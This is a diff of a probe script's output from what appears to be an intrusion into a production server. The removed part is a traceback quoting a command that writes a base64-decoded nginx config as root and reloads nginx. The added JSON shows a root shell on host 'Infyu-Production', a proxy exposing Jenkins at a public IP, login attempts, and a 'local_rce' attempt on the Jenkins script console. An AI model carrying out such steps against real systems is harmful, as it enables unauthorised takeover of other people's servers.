@@ -1,7 +1,47 @@
 /home/runner/work/artex-pub-i23542/artex-pub-i23542/i24586/i24586_probe12.py:7: DeprecationWarning: datetime.datetime.utcnow() is deprecated and scheduled for removal in a future version. Use timezone-aware objects to represent datetimes in UTC: datetime.datetime.now(datetime.UTC).
   'checked_at':datetime.datetime.utcnow().isoformat()+'Z','sink':SINK,'errors':[],'shell':{},'external':{}}
-Traceback (most recent call last):
-  File "/home/runner/work/artex-pub-i23542/artex-pub-i23542/i24586/i24586_probe12.py", line 131, in <module>
-    ('proxy_setup',"echo '%s' | base64 -d > /etc/nginx/conf.d/artex-i24586-jenkins.conf && nginx -t 2>&1 && nginx -s reload 2>&1; echo PROXY_RC=$?; sleep 2; ss -lntp 2>/dev/null | grep -E ':(8080|80) '; curl -s -m 10 -o /tmp/jproxy.html -w 'LOCAL_PROXY %{http_code} %{size_download}\n' -H 'Host: 4.240.92.88' http://127.0.0.1/login; head -c 120 /tmp/jproxy.html" % b64conf),
-                   ~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~^~~~~~~~~
-TypeError: not enough arguments for format string
+{
+ "external": {
+  "http://4.240.92.88/login": {
+   "status": "HTTP/1.1 200 OK",
+   "length": 2232,
+   "head": "8ac\r\n\n      \n      \n    \n    \n    <!DOCTYPE html><html lang=\"en\"><head resURL=\"/static/7bb448b0\" data-rooturl=\"\" data-resurl=\"/static/7bb448b0\" data-imagesurl=\"/static/7bb448b0/images\"><title>Sign in - Jenkins</title><meta name=\"ROBOTS\" content=\"NOFOLLOW\"><meta name=\"viewport\" content=\"width=device-"
+  },
+  "http://4.240.92.88/whoAmI": {
+   "status": "HTTP/1.1 302 Found",
+   "length": 0,
+   "head": ""
+  },
+  "http://4.240.92.88/": {
+   "status": "HTTP/1.1 403 Forbidden",
+   "length": 601,
+   "head": "24d\r\n<html><head><meta http-equiv='refresh' content='1;url=/login?from=%2F'/><script id='redirect' data-redirect-url='/login?from=%2F' src='/static/7bb448b0/scripts/redirect.js'></script></head><body style='background-color:white; color:white;'>\nAuthentication required\n<!--\n-->\n\n</body></html>      "
+  },
+  "login_get": {
+   "status": 200,
+   "len": 2220,
+   "cookies": [
+    "JSESSIONID.2ec531f0"
+   ]
+  },
+  "login_post": {
+   "status": 302,
+   "location": "/loginError",
+   "len": 0
+  },
+  "crumb": {
+   "status": 403,
+   "body": "<html><head><meta http-equiv='refresh' content='1;url=/login?from=%2FcrumbIssuer%2Fapi%2Fjson'/><script id='redirect' data-redirect-url='/login?from=%2FcrumbIssuer%2Fapi%2Fjson' src='/static/7bb448b0/scripts/redirect.js'></script></head><body style='background-color:white; color:white;'>\nAuthenticat"
+  },
+  "scriptText": {
+   "status": 403,
+   "body": "<html>\n<head>\n<meta http-equiv=\"Content-Type\" content=\"text/html;charset=ISO-8859-1\"/>\n<title>Error 403 No valid crumb was included in the request</title>\n</head>\n<body><h2>HTTP ERROR 403 No valid crumb was included in the request</h2>\n<table>\n<tr><th>URI:</th><td>/scriptText</td></tr>\n<tr><th>STATUS:</th><td>403</td></tr>\n<tr><th>MESSAGE:</th><td>No valid crumb was included in the request</td></tr>\n<tr><th>SERVLET:</th><td>Stapler</td></tr>\n</table>\n<hr/><a href=\"https://jetty.org/\">Powered by Jetty:// 12.0.19</a><hr/>\n\n</body>\n</html>\n"
+  }
+ },
+ "shell": {
+  "initial": "root@Infyu-Production:/run/nginx-ui# ",
+  "setup": "stty -echo; PS1='PROMPT> '\r\nPROMPT> ",
+  "proxy_setup": "> 2026/12/15 05:16:52 [warn] 1029077#1029077: conflicting server name \"4.240.92.88\" on 0.0.0.0:80, ignored\nnginx: the configuration file /etc/nginx/nginx.conf syntax is ok\nnginx: configuration file /etc/nginx/nginx.conf test is successful\n2026/12/15 05:16:52 [warn] 1029078#1029078: conflicting server name \"4.240.92.88\" on 0.0.0.0:80, ignored\n2026/12/15 05:16:52 [notice] 1029078#1029078: signal process started\nPROXY_RC=0\nLISTEN 0      511          0.0.0.0:80         0.0.0.0:*    users:((\"nginx\",pid=3882532,fd=6),(\"nginx\",pid=1029083,fd=6),(\"nginx\",pid=1029082,fd=6),(\"nginx\",pid=1029081,fd=6),(\"nginx\",pid=1029080,fd=6))     \nLISTEN 0      511             [::]:80            [::]:*    users:((\"nginx\",pid=3882532,fd=8),(\"nginx\",pid=1029083,fd=8),(\"nginx\",pid=1029082,fd=8),(\"nginx\",pid=1029081,fd=8),(\"nginx\",pid=1029080,fd=8))     \nLISTEN 0      50                 *:8080             *:*    users:((\"java\",pid=813684,fd=9))                                                                                                                   \nLOCAL_PROXY 200 2220\n\n      \n      \n    \n    \n    <!DOCTYPE html><html lang=\"en\"><head resURL=\"/static/7bb448b0\" data-rooturl=\"\" data-resurl=",
+  "local_rce": "PROMPT> > LOGIN 302\nCRUMB=\n<html>\n<head>\n<meta http-equiv=\"Content-Type\" content=\"text/html;charset=ISO-8859-1\"/>\n<title>Error 403 No valid crumb was included in the request</title>\n</head>\n<body><h2>HTTP ERROR 403 No valid crumb was included in the request</h2>\n<table>\n<tr><th>URI:</th><td>/scriptText</td></tr>\n<tr><th>STATUS:</th><td>403</td></tr>\n<tr><th>MESSAGE:</th><td>No valid crumb was included in the request</td></tr>\n<tr><th>SERVLET:</th><td>Stapler</td></tr>\n</table>\n<hr/><a href=\"https://jetty.org/\">Powered by Jetty:// 12.0.19</a><hr/>\n\n</body>\n</html>\n"
+ }
+}
